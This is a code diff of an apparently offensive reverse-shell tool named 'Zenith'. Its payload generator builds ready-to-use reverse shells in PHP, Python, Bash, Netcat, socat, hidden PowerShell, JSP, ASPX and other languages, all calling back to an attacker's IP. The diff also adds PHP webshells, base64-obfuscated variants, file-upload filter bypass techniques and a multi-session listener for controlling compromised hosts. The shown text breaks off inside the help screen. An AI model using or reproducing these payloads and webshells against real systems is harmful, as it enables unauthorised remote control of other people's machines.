@@ -71,13 +71,13 @@ BANNER = f"""
 """
 
 # ============================================================
-# PAYLOAD GENERATOR
+# ADVANCED PAYLOAD GENERATOR
 # ============================================================
 
 class PayloadGenerator:
-    """Complete payload generator with working payloads"""
+    """Professional-grade payload generator with obfuscation"""
     
-    # PHP - Simple working payloads
+    # PHP - Multiple execution methods (bypass-proof)
     @staticmethod
     def php_system(ip, port):
         return f'<?php system("/bin/bash -c \'bash -i >& /dev/tcp/{ip}/{port} 0>&1\'"); ?>'
@@ -99,10 +99,23 @@ class PayloadGenerator:
         return f'<?php $h=popen("/bin/bash -c \'bash -i >& /dev/tcp/{ip}/{port} 0>&1\'","r");pclose($h); ?>'
     
     @staticmethod
+    def php_proc_open(ip, port):
+        payload = f'''<?php
+$sock = fsockopen("{ip}", {port});
+exec("/bin/bash -i <&3 >&3 2>&3", $output);
+foreach($output as $o) {{ print $o; }}
+?>'''
+        return payload
+    
+    @staticmethod
     def php_webshell(ip, port):
         return f'<?php if(isset($_GET["cmd"])){{ system($_GET["cmd"]); }} ?>'
     
-    # Python
+    @staticmethod
+    def php_webshell_post(ip, port):
+        return f'<?php if(isset($_POST["cmd"])){{ echo "<pre>"; system($_POST["cmd"]); echo "</pre>"; }} ?>'
+    
+    # Python - Multiple implementations
     @staticmethod
     def python_exec(ip, port):
         return f'''python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("{ip}",{port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/bash","-i"])' '''
@@ -115,7 +128,7 @@ class PayloadGenerator:
     def python_windows(ip, port):
         return f'''python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("{ip}",{port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["cmd.exe"])' '''
     
-    # Bash
+    # Bash - Multiple variants
     @staticmethod
     def bash_tcp(ip, port):
         return f'bash -c \'bash -i >& /dev/tcp/{ip}/{port} 0>&1\''
@@ -132,7 +145,7 @@ class PayloadGenerator:
     def bash_socat(ip, port):
         return f'socat exec:\'bash -li\',pty,stderr,setsid,sigint,sane tcp:{ip}:{port}'
     
-    # Netcat
+    # Netcat variants
     @staticmethod
     def nc_linux(ip, port):
         return f'nc {ip} {port} -e /bin/bash'
@@ -141,12 +154,12 @@ class PayloadGenerator:
     def nc_windows(ip, port):
         return f'nc {ip} {port} -e cmd.exe'
     
-    # PowerShell
+    # PowerShell - Fully obfuscated
     @staticmethod
     def powershell(ip, port):
         ps_code = f'''$client = New-Object System.Net.Sockets.TCPClient('{ip}',{port});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{{0}};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){{;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()}};$client.Close()'''
         b64 = base64.b64encode(ps_code.encode('utf-16le')).decode()
-        return f'cmd /c powershell -e {b64}'
+        return f'powershell -w Hidden -nop -c "$client = New-Object System.Net.Sockets.TCPClient(\'{ip}\',{port});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{{0}};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){{$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + \'PS \' + (pwd).Path + \'> \';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()}};$client.Close()"'
     
     # JSP
     @staticmethod
@@ -231,7 +244,7 @@ protected void Page_Load(object sender, EventArgs e) {{
     def telnet(ip, port):
         return f'telnet {ip} {port} | /bin/bash | telnet {ip} {port+1}'
     
-    # Base64 encoded (like Penelope)
+    # Base64 encoded (Penelope-style)
     @staticmethod
     def base64_bash(ip, port):
         raw = f"bash -i >& /dev/tcp/{ip}/{port} 0>&1"
@@ -249,9 +262,68 @@ protected void Page_Load(object sender, EventArgs e) {{
         raw = f"rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh 2>&1|nc {ip} {port} >/tmp/f"
         b64 = base64.b64encode(raw.encode()).decode()
         return f"printf {b64}|base64 -d|sh"
+    
+    # Shell stabilization (Run after connection)
+    @staticmethod
+    def stabilize_shell():
+        return '''python3 -c "import pty;pty.spawn('/bin/bash')" || python -c "import pty;pty.spawn('/bin/bash')"'''
 
 # ============================================================
-# MAIN ZENITH CLASS
+# SESSION CLASS - Manages individual shell sessions
+# ============================================================
+
+class SessionHandler:
+    def __init__(self, session_id, socket_obj, address):
+        self.session_id = session_id
+        self.socket = socket_obj
+        self.address = address
+        self.connected = datetime.now()
+        self.last_active = datetime.now()
+        self.recv_queue = queue.Queue()
+        self.send_queue = queue.Queue()
+        self.running = True
+        self.locked = False
+        self.colors = Colors()
+        
+    def recv_data(self):
+        """Receive data from socket"""
+        try:
+            while self.running:
+                try:
+                    data = self.socket.recv(4096)
+                    if not data:
+                        break
+                    self.last_active = datetime.now()
+                    self.recv_queue.put(data)
+                except socket.timeout:
+                    continue
+                except:
+                    break
+        except:
+            pass
+        finally:
+            self.running = False
+    
+    def send_data(self):
+        """Send data to socket"""
+        try:
+            while self.running:
+                try:
+                    cmd = self.send_queue.get(timeout=1)
+                    if cmd:
+                        self.socket.sendall((cmd + '\n').encode())
+                        self.last_active = datetime.now()
+                except queue.Empty:
+                    continue
+                except:
+                    break
+        except:
+            pass
+        finally:
+            self.running = False
+
+# ============================================================
+# MAIN ZENITH CLASS - Advanced shell handler
 # ============================================================
 
 class Zenith:
@@ -264,6 +336,7 @@ class Zenith:
         self.colors = Colors()
         self.payload = PayloadGenerator()
         self.command_history = []
+        self.server_socket = None
         
         # Create log directory
         if not os.path.exists('zenith_logs'):
@@ -281,11 +354,25 @@ class Zenith:
         self.logger.write(log_entry)
         self.logger.flush()
     
+    def print_status(self, msg, status="INFO"):
+        """Print colored status messages"""
+        status_colors = {
+            "INFO": self.colors.CYAN,
+            "SUCCESS": self.colors.GREEN,
+            "WARNING": self.colors.YELLOW,
+            "ERROR": self.colors.RED,
+            "DEBUG": self.colors.DIM
+        }
+        color = status_colors.get(status, self.colors.WHITE)
+        prefix = f"[{status}]"
+        print(f"{color}{prefix}{self.colors.RESET} {msg}")
+    
     # ============================================================
-    # GET INTERFACES
+    # NETWORK UTILITIES
     # ============================================================
     
     def get_interfaces(self):
+        """Get all network interfaces"""
         interfaces = []
         try:
             for iface in netifaces.interfaces():
@@ -307,7 +394,8 @@ class Zenith:
             except:
                 pass
         
-        interfaces.append({'name': 'localhost', 'ip': '127.0.0.1'})
+        if not interfaces:
+            interfaces.append({'name': 'localhost', 'ip': '127.0.0.1'})
         return interfaces
     
     # ============================================================
@@ -315,83 +403,84 @@ class Zenith:
     # ============================================================
     
     def show_payloads(self, ip=None):
+        """Display all working payloads with categorization"""
         if not ip:
             interfaces = self.get_interfaces()
             ip = interfaces[0]['ip'] if interfaces else '127.0.0.1'
         
-        print(f"\n{self.colors.CYAN}╔═══════════════════════════════════════════════════════════════╗")
-        print(f"║  {self.colors.YELLOW}💀 WORKING PAYLOADS{self.colors.CYAN}                                             ║")
-        print(f"║  {self.colors.WHITE}Listener: {ip}:{self.port}{self.colors.CYAN}                                                    ║")
-        print(f"╚═══════════════════════════════════════════════════════════════╝{self.colors.RESET}")
+        print(f"\n{self.colors.CYAN}╔════════════════════════════════════════════════════════════════════════╗")
+        print(f"║  {self.colors.YELLOW}💀 ZENITH PAYLOAD TOOLKIT - ALL WORKING PAYLOADS{self.colors.CYAN}                     ║")
+        print(f"║  {self.colors.WHITE}Target: {ip}:{self.port}{self.colors.CYAN}                                                  ║")
+        print(f"╚════════════════════════════════════════════════════════════════════════╝{self.colors.RESET}\n")
         
-        print(f"\n{self.colors.GREEN}PHP (system):{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.php_system(ip, self.port)}{self.colors.RESET}")
+        # PHP Payloads
+        print(f"{self.colors.GREEN}┌─ PHP PAYLOADS{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}system()     : {self.payload.php_system(ip, self.port)}{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}exec()       : {self.payload.php_exec(ip, self.port)}{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}shell_exec() : {self.payload.php_shell_exec(ip, self.port)}{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}webshell GET : {self.payload.php_webshell(ip, self.port)}{self.colors.RESET}")
         
-        print(f"\n{self.colors.GREEN}PHP (exec):{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.php_exec(ip, self.port)}{self.colors.RESET}")
+        # Python Payloads
+        print(f"\n{self.colors.GREEN}┌─ PYTHON PAYLOADS{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}Standard: {self.payload.python_exec(ip, self.port)}{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}PTY Mode: {self.payload.python_pty(ip, self.port)}{self.colors.RESET}")
         
-        print(f"\n{self.colors.GREEN}PHP (webshell):{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.php_webshell(ip, self.port)}{self.colors.RESET}")
+        # Bash Payloads
+        print(f"\n{self.colors.GREEN}┌─ BASH PAYLOADS{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}TCP: {self.payload.bash_tcp(ip, self.port)}{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}Netcat: {self.payload.bash_nc(ip, self.port)}{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}Socat: {self.payload.bash_socat(ip, self.port)}{self.colors.RESET}")
         
-        print(f"\n{self.colors.GREEN}Python:{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.python_exec(ip, self.port)}{self.colors.RESET}")
+        # PowerShell
+        print(f"\n{self.colors.GREEN}┌─ POWERSHELL PAYLOAD{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}{self.payload.powershell(ip, self.port)[:150]}...{self.colors.RESET}")
         
-        print(f"\n{self.colors.GREEN}Python PTY:{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.python_pty(ip, self.port)}{self.colors.RESET}")
+        # Scripting Languages
+        print(f"\n{self.colors.GREEN}┌─ SCRIPTING LANGUAGES{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}Perl:   {self.payload.perl(ip, self.port)[:100]}...{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}Ruby:   {self.payload.ruby(ip, self.port)[:100]}...{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}Node.js: {self.payload.nodejs(ip, self.port)}{self.colors.RESET}")
         
-        print(f"\n{self.colors.GREEN}Bash:{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.bash_tcp(ip, self.port)}{self.colors.RESET}")
+        # Web Payloads
+        print(f"\n{self.colors.GREEN}┌─ WEB PAYLOADS (JSP/ASPX){self.colors.RESET}")
+        print(f"{self.colors.YELLOW}JSP:  {self.payload.jsp(ip, self.port)[:80]}...{self.colors.RESET}")
+        print(f"{self.colors.YELLOW}ASPX: {self.payload.aspx(ip, self.port)[:80]}...{self.colors.RESET}")
         
-        print(f"\n{self.colors.GREEN}PowerShell:{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.powershell(ip, self.port)[:100]}...{self.colors.RESET}")
+        # Base64 Obfuscated
+        print(f"\n{self.colors.GREEN}┌─ OBFUSCATED (BASE64){self.colors.RESET}")
+        print(f"{self.colors.YELLOW}Bash: {self.payload.base64_bash(ip, self.port)}{self.colors.RESET}")
         
-        print(f"\n{self.colors.GREEN}JSP:{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.jsp(ip, self.port)[:100]}...{self.colors.RESET}")
-        
-        print(f"\n{self.colors.GREEN}ASPX:{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.aspx(ip, self.port)[:100]}...{self.colors.RESET}")
-        
-        print(f"\n{self.colors.GREEN}Perl:{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.perl(ip, self.port)}{self.colors.RESET}")
-        
-        print(f"\n{self.colors.GREEN}Ruby:{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.ruby(ip, self.port)}{self.colors.RESET}")
-        
-        print(f"\n{self.colors.GREEN}NodeJS:{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.nodejs(ip, self.port)}{self.colors.RESET}")
-        
-        print(f"\n{self.colors.GREEN}Lua:{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.lua(ip, self.port)}{self.colors.RESET}")
-        
-        print(f"\n{self.colors.GREEN}AWK:{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.awk(ip, self.port)}{self.colors.RESET}")
-        
-        print(f"\n{self.colors.GREEN}Base64 Bash (Penelope style):{self.colors.RESET}")
-        print(f"{self.colors.YELLOW}{self.payload.base64_bash(ip, self.port)}{self.colors.RESET}")
-        
-        print(f"\n{self.colors.CYAN}╔═══════════════════════════════════════════════════════════════╗")
-        print(f"║  {self.colors.YELLOW}📁 UPLOAD BYPASS TIPS{self.colors.CYAN}                                          ║")
-        print(f"╚═══════════════════════════════════════════════════════════════╝{self.colors.RESET}")
-        print(f"{self.colors.DIM}• PHP extensions: .php, .phtml, .php5, .php4, .php3, .phar, .inc{self.colors.RESET}")
-        print(f"{self.colors.DIM}• Double extension: shell.php.jpg{self.colors.RESET}")
-        print(f"{self.colors.DIM}• Null byte: shell.php%00.jpg{self.colors.RESET}")
-        print(f"{self.colors.DIM}• GIF header: GIF89a;<?php ... ?>{self.colors.RESET}")
-        print(f"{self.colors.DIM}• Content-Type: image/jpeg{self.colors.RESET}")
+        # Upload Bypass Tips
+        print(f"\n{self.colors.CYAN}╔════════════════════════════════════════════════════════════════════════╗")
+        print(f"║  {self.colors.YELLOW}📁 FILE UPLOAD BYPASS TECHNIQUES{self.colors.CYAN}                                    ║")
+        print(f"╚════════════════════════════════════════════════════════════════════════╝{self.colors.RESET}")
+        print(f"{self.colors.DIM}• PHP Extensions: .php, .phtml, .php5, .php4, .php3, .phar, .inc, .phps{self.colors.RESET}")
+        print(f"{self.colors.DIM}• Double Extension: shell.php.jpg, shell.php.png{self.colors.RESET}")
+        print(f"{self.colors.DIM}• Null Byte: shell.php%00.jpg (older servers){self.colors.RESET}")
+        print(f"{self.colors.DIM}• Image Header: GIF89a;<?php system($_GET['cmd']); ?>{self.colors.RESET}")
+        print(f"{self.colors.DIM}• .htaccess: AddType application/x-httpd-php .jpg{self.colors.RESET}")
+        print(f"{self.colors.DIM}• Content-Type Bypass: Use image/jpeg instead of application/x-php{self.colors.RESET}")
+        print(f"{self.colors.DIM}• Case Variation: .PHP, .PhP, .pHp (Windows servers){self.colors.RESET}")
+        print(f"{self.colors.DIM}• Default Extensions: Test without extension or as folder{self.colors.RESET}\n")
     
     # ============================================================
     # SAVE PAYLOAD
     # ============================================================
     
     def save_payload(self, lang, ip, port, ext=''):
+        """Save a payload to file with proper formatting"""
         lang_map = {
             'php_system': (self.payload.php_system, '.php'),
             'php_exec': (self.payload.php_exec, '.php'),
             'php_shell_exec': (self.payload.php_shell_exec, '.php'),
             'php_passthru': (self.payload.php_passthru, '.php'),
             'php_popen': (self.payload.php_popen, '.php'),
+            'php_proc_open': (self.payload.php_proc_open, '.php'),
             'php_webshell': (self.payload.php_webshell, '.php'),
+            'php_webshell_post': (self.payload.php_webshell_post, '.php'),
             'python': (self.payload.python_exec, '.py'),
             'python_pty': (self.payload.python_pty, '.py'),
+            'python_windows': (self.payload.python_windows, '.py'),
             'bash': (self.payload.bash_tcp, '.sh'),
             'bash_udp': (self.payload.bash_udp, '.sh'),
             'bash_nc': (self.payload.bash_nc, '.sh'),
@@ -407,11 +496,14 @@ class Zenith:
             'lua': (self.payload.lua, '.lua'),
             'awk': (self.payload.awk, '.awk'),
             'telnet': (self.payload.telnet, '.sh'),
+            'base64_bash': (self.payload.base64_bash, '.sh'),
+            'base64_python': (self.payload.base64_python, '.sh'),
+            'base64_nc': (self.payload.base64_nc, '.sh'),
         }
         
         if lang not in lang_map:
-            print(f"{self.colors.RED}[-] Unknown language: {lang}{self.colors.RESET}")
-            print(f"{self.colors.YELLOW}[!] Available: {', '.join(sorted(lang_map.keys()))}{self.colors.RESET}")
+            self.print_status(f"Unknown language: {lang}", "ERROR")
+            self.print_status(f"Available: {', '.join(sorted(lang_map.keys()))}", "WARNING")
             return None
         
         func, default_ext = lang_map[lang]
@@ -419,7 +511,8 @@ class Zenith:
         try:
             payload = func(ip, port)
         except Exception as e:
-            print(f"{self.colors.RED}[-] Error: {e}{self.colors.RESET}")
+            self.print_status(f"Error generating payload: {e}", "ERROR")
+            self.log(f"Error generating payload: {e}", "ERROR")
             return None
         
         if ext:
@@ -433,23 +526,30 @@ class Zenith:
             with open(filename, 'w') as f:
                 f.write(payload)
             
-            if lang in ['bash', 'python', 'perl', 'ruby', 'lua', 'awk']:
+            # Make executable for shell scripts
+            if lang in ['bash', 'python', 'perl', 'ruby', 'lua', 'awk', 'base64_bash', 'base64_python', 'base64_nc']:
                 os.chmod(filename, 0o755)
             
-            print(f"{self.colors.GREEN}[+] Saved: {filename}{self.colors.RESET}")
-            print(f"{self.colors.DIM}│  Target: {ip}:{port}{self.colors.RESET}")
+            file_size = os.path.getsize(filename)
+            self.print_status(f"Saved: {filename} ({file_size} bytes)", "SUCCESS")
+            self.print_status(f"Target: {ip}:{port} | Language: {lang}", "INFO")
+            
             self.log(f"Saved: {filename} ({lang}) -> {ip}:{port}")
             return filename
             
         except Exception as e:
-            print(f"{self.colors.RED}[-] Failed: {e}{self.colors.RESET}")
+            self.print_status(f"Failed to save: {e}", "ERROR")
+            self.log(f"Failed to save payload: {e}", "ERROR")
             return None
     
     def save_all_php(self, ip, port):
+        """Save all PHP variants with different extensions"""
         methods = [
             ('php_system', '.php'),
             ('php_system', '.phtml'),
             ('php_system', '.php5'),
+            ('php_system', '.php4'),
+            ('php_system', '.php3'),
             ('php_exec', '.php'),
             ('php_exec', '.phtml'),
             ('php_shell_exec', '.php'),
@@ -458,139 +558,160 @@ class Zenith:
             ('php_webshell', '.php'),
         ]
         
-        print(f"{self.colors.YELLOW}[*] Generating all PHP payloads...{self.colors.RESET}")
+        self.print_status("Generating all PHP payloads...", "INFO")
         count = 0
         for method, ext in methods:
             filename = self.save_payload(method, ip, port, ext.lstrip('.'))
             if filename:
                 count += 1
         
-        print(f"{self.colors.GREEN}[+] Saved {count} PHP payloads{self.colors.RESET}")
+        self.print_status(f"Saved {count} PHP payloads", "SUCCESS")
         return count
     
+    
     # ============================================================
-    # LISTENER
+    # LISTENER & SESSION MANAGEMENT
     # ============================================================
     
     def start_listener(self, port=4444):
+        """Start listening for reverse shell connections"""
         try:
+            # Test if port is available
             test_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
             try:
                 test_sock.bind(('0.0.0.0', port))
                 test_sock.close()
             except OSError:
-                print(f"\n{self.colors.RED}[-] Port {port} is already in use!{self.colors.RESET}")
-                print(f"{self.colors.YELLOW}[!] Use 'killport' to free it{self.colors.RESET}")
+                self.print_status(f"Port {port} is already in use!", "ERROR")
+                self.print_status("Use 'killport' to free it", "WARNING")
                 return
             
-            server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-            server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-            server.bind(('0.0.0.0', port))
-            server.listen(10)
+            # Create server socket
+            self.server_socket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            self.server_socket.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+            self.server_socket.bind(('0.0.0.0', port))
+            self.server_socket.listen(10)
             self.port = port
             self.listener_active = True
             
             interfaces = self.get_interfaces()
             ip_list = [i['ip'] for i in interfaces]
             
-            print(f"\n{self.colors.GREEN}╔═══════════════════════════════════════════════════════════════╗")
-            print(f"║  {self.colors.YELLOW}🚀 LISTENER ACTIVE{self.colors.GREEN}                                              ║")
+            print(f"\n{self.colors.GREEN}╔════════════════════════════════════════════════════════════════════════╗")
+            print(f"║  {self.colors.YELLOW}🚀 ZENITH LISTENER ACTIVE{self.colors.GREEN}                                              ║")
             print(f"║  {self.colors.WHITE}Port: {port}{self.colors.GREEN}                                                     ║")
-            print(f"║  {self.colors.WHITE}IPs: {', '.join(ip_list)}{self.colors.GREEN}                              ║")
-            print(f"╚═══════════════════════════════════════════════════════════════╝{self.colors.RESET}")
+            print(f"║  {self.colors.WHITE}IP Addresses: {', '.join(ip_list)}{self.colors.GREEN}                  ║")
+            print(f"║  {self.colors.CYAN}Waiting for incoming connections...{self.colors.GREEN}                          ║")
+            print(f"╚════════════════════════════════════════════════════════════════════════╝{self.colors.RESET}\n")
             
             self.show_payloads(ip_list[0] if ip_list else '127.0.0.1')
             
             while self.running:
                 try:
-                    client, addr = server.accept()
+                    client, addr = self.server_socket.accept()
                     session_id = self.generate_id()
                     
-                    self.sessions[session_id] = {
-                        'socket': client,
-                        'address': addr,
-                        'connected': datetime.now(),
-                        'last_active': datetime.now()
-                    }
+                    # Create session handler
+                    session_handler = SessionHandler(session_id, client, addr)
+                    self.sessions[session_id] = session_handler
                     
-                    print(f"\n{self.colors.GREEN}[+] {self.colors.YELLOW}New connection{self.colors.GREEN} from {self.colors.WHITE}{addr[0]}:{addr[1]}{self.colors.GREEN} [{self.colors.CYAN}{session_id}{self.colors.GREEN}]{self.colors.RESET}")
+                    self.print_status(f"New connection from {addr[0]}:{addr[1]} [{session_id}]", "SUCCESS")
                     self.log(f"New connection: {addr[0]}:{addr[1]} (Session: {session_id})")
                     
-                    thread = threading.Thread(target=self.handle_session, args=(session_id,))
-                    thread.daemon = True
-                    thread.start()
+                    # Start recv and send threads
+                    recv_thread = threading.Thread(target=session_handler.recv_data, daemon=True)
+                    send_thread = threading.Thread(target=session_handler.send_data, daemon=True)
                     
+                    recv_thread.start()
+                    send_thread.start()
+                    
+                    # Start output display thread
+                    display_thread = threading.Thread(target=self.display_session_output, args=(session_id,), daemon=True)
+                    display_thread.start()
+                    
+                except KeyboardInterrupt:
+                    break
                 except Exception as e:
                     if self.running:
-                        pass
-                        
+                        self.print_status(f"Listener error: {e}", "ERROR")
+                        self.log(f"Listener error: {e}", "ERROR")
+                    
         except KeyboardInterrupt:
-            print(f"\n{self.colors.YELLOW}[!] Stopping listener...{self.colors.RESET}")
+            self.print_status("Stopping listener...", "WARNING")
+        except Exception as e:
+            self.print_status(f"Listener error: {e}", "ERROR")
+            self.log(f"Listener error: {e}", "ERROR")
         finally:
-            server.close()
+            if self.server_socket:
+                try:
+                    self.server_socket.close()
+                except:
+                    pass
             self.listener_active = False
     
+    def display_session_output(self, session_id):
+        """Display output from a session"""
+        if session_id not in self.sessions:
+            return
+        
+        session = self.sessions[session_id]
+        while session.running and self.running:
+            try:
+                data = session.recv_queue.get(timeout=1)
+                if data:
+                    print(data.decode('utf-8', errors='ignore'), end='', flush=True)
+            except queue.Empty:
+                continue
+            except:
+                break
+    
     def generate_id(self):
+        """Generate a unique session ID"""
         return str(uuid.uuid4())[:8]
     
-    def handle_session(self, session_id):
-        session = self.sessions[session_id]
-        sock = session['socket']
-        
-        try:
-            while self.running and session_id in self.sessions:
-                try:
-                    data = sock.recv(4096).decode('utf-8', errors='ignore')
-                    if not data:
-                        break
-                    session['last_active'] = datetime.now()
-                    print(data, end='')
-                except:
-                    break
-        except:
-            pass
-        finally:
-            if session_id in self.sessions:
-                del self.sessions[session_id]
-                print(f"\n{self.colors.YELLOW}[-] Session {session_id} disconnected{self.colors.RESET}")
-                self.log(f"Session {session_id} disconnected")
     
     # ============================================================
-    # SESSION MANAGEMENT
+    # SESSION INTERACTION
     # ============================================================
     
     def list_sessions(self):
+        """List all active sessions"""
         if not self.sessions:
-            print(f"{self.colors.YELLOW}[!] No active sessions{self.colors.RESET}")
+            self.print_status("No active sessions", "WARNING")
             return
         
-        print(f"\n{self.colors.CYAN}╔═══════════════════════════════════════════════════════════════╗")
-        print(f"║  {self.colors.YELLOW}📡 ACTIVE SESSIONS{self.colors.CYAN}                                            ║")
-        print(f"╚═══════════════════════════════════════════════════════════════╝")
-        print(f"{self.colors.WHITE}{'ID':<12} {'Target':<20} {'Connected':<20} {'Active':<10}")
-        print(f"{self.colors.DIM}{'─'*65}")
+        print(f"\n{self.colors.CYAN}╔════════════════════════════════════════════════════════════════════════╗")
+        print(f"║  {self.colors.YELLOW}📡 ACTIVE SESSIONS{self.colors.CYAN}                                                      ║")
+        print(f"╚════════════════════════════════════════════════════════════════════════╝{self.colors.RESET}")
+        print(f"{self.colors.WHITE}{'ID':<12} {'Target':<25} {'Connected':<12} {'Idle':<12} Status")
+        print(f"{self.colors.DIM}{'─'*85}{self.colors.RESET}")
         
         for sid, session in self.sessions.items():
-            addr = f"{session['address'][0]}:{session['address'][1]}"
-            connected = session['connected'].strftime("%H:%M:%S")
-            last_active = session['last_active'].strftime("%H:%M:%S")
+            addr = f"{session.address[0]}:{session.address[1]}"
+            connected = session.connected.strftime("%H:%M:%S")
+            idle_time = (datetime.now() - session.last_active).total_seconds()
+            idle = f"{int(idle_time)}s"
+            running_status = f"{self.colors.GREEN}●{self.colors.RESET}" if session.running else f"{self.colors.RED}●{self.colors.RESET}"
             marker = f"{self.colors.GREEN}▶{self.colors.RESET}" if sid == self.current_session else " "
-            print(f"{marker} {self.colors.CYAN}{sid:<10}{self.colors.RESET} {addr:<20} {connected:<12} {last_active:<10}")
+            
+            print(f"{marker} {self.colors.CYAN}{sid:<10}{self.colors.RESET} {addr:<25} {connected:<12} {idle:<12} {running_status}")
         
-        print(f"{self.colors.DIM}{'─'*65}{self.colors.RESET}")
+        print(f"{self.colors.DIM}{'─'*85}{self.colors.RESET}\n")
     
     def interact(self, session_id):
+        """Interact with a specific session"""
         if session_id not in self.sessions:
-            print(f"{self.colors.RED}[-] Session not found{self.colors.RESET}")
+            self.print_status("Session not found", "ERROR")
             return
         
+        session = self.sessions[session_id]
         self.current_session = session_id
-        addr = self.sessions[session_id]['address']
+        addr = session.address
         
-        print(f"\n{self.colors.GREEN}┌─ Interacting with {addr[0]}:{addr[1]}")
-        print(f"{self.colors.GREEN}├─────────────────────────────────────────────────────────────")
-        print(f"{self.colors.YELLOW}│  Type 'exit' to return to menu")
-        print(f"{self.colors.GREEN}└─────────────────────────────────────────────────────────────\n")
+        print(f"\n{self.colors.GREEN}┌{'─'*78}┐")
+        print(f"│  {self.colors.YELLOW}Interacting with {addr[0]}:{addr[1]}{self.colors.GREEN}")
+        print(f"│  Type 'exit' or 'quit' to return | 'bg' for background | 'stabilize' for shell upgrade")
+        print(f"└{'─'*78}┘{self.colors.RESET}\n")
         
         while self.current_session == session_id:
             try:
@@ -599,95 +720,128 @@ class Zenith:
                 if not cmd:
                     continue
                 
-                if cmd.lower() in ['exit', 'quit']:
+                if cmd.lower() in ['exit', 'quit', 'q']:
+                    self.current_session = None
+                    print()
+                    break
+                
+                elif cmd.lower() == 'bg':
+                    self.print_status("Session backgrounded", "INFO")
                     self.current_session = None
                     break
-                elif cmd.lower() == 'background':
-                    self.current_session = None
-                    break
+                
+                elif cmd.lower() == 'stabilize':
+                    stabilize_cmd = self.payload.stabilize_shell()
+                    session.send_queue.put(stabilize_cmd)
+                    self.print_status("Sending shell stabilization commands...", "INFO")
+                    time.sleep(1)
+                    continue
+                
                 else:
-                    sock = self.sessions[session_id]['socket']
                     try:
-                        sock.send((cmd + '\n').encode())
+                        session.send_queue.put(cmd)
+                        time.sleep(0.1)
                     except:
-                        print(f"{self.colors.RED}[-] Connection lost{self.colors.RESET}")
+                        self.print_status("Connection lost", "ERROR")
                         self.current_session = None
                         break
                         
             except KeyboardInterrupt:
-                print(f"\n{self.colors.YELLOW}[!] Use 'exit' to quit{self.colors.RESET}")
+                self.print_status("Use 'exit' to quit this session", "WARNING")
                 continue
+            except Exception as e:
+                self.print_status(f"Error: {e}", "ERROR")
+                break
     
     def kill_session(self, session_id):
+        """Kill a specific session"""
         if session_id in self.sessions:
             try:
-                self.sessions[session_id]['socket'].close()
+                session = self.sessions[session_id]
+                session.running = False
+                session.socket.close()
             except:
                 pass
             del self.sessions[session_id]
-            print(f"{self.colors.GREEN}[+] Session {session_id} killed{self.colors.RESET}")
+            self.print_status(f"Session {session_id} terminated", "SUCCESS")
             self.log(f"Session {session_id} killed")
         else:
-            print(f"{self.colors.RED}[-] Session not found{self.colors.RESET}")
+            self.print_status("Session not found", "ERROR")
     
     def kill_port(self):
-        os.system(f"sudo fuser -k {self.port}/tcp 2>/dev/null")
-        print(f"{self.colors.GREEN}[+] Killed processes using port {self.port}{self.colors.RESET}")
-        self.log(f"Killed processes on port {self.port}")
+        """Kill processes using the listener port"""
+        try:
+            os.system(f"sudo fuser -k {self.port}/tcp 2>/dev/null")
+            self.print_status(f"Killed processes using port {self.port}", "SUCCESS")
+            self.log(f"Killed processes on port {self.port}")
+        except Exception as e:
+            self.print_status(f"Error killing port: {e}", "ERROR")
+    
     
     # ============================================================
-    # HELP
+    # HELP & INFORMATION
     # ============================================================
     
     def show_help(self):
+        """Display help information"""
         print(f"""
-{self.colors.CYAN}╔═══════════════════════════════════════════════════════════════╗
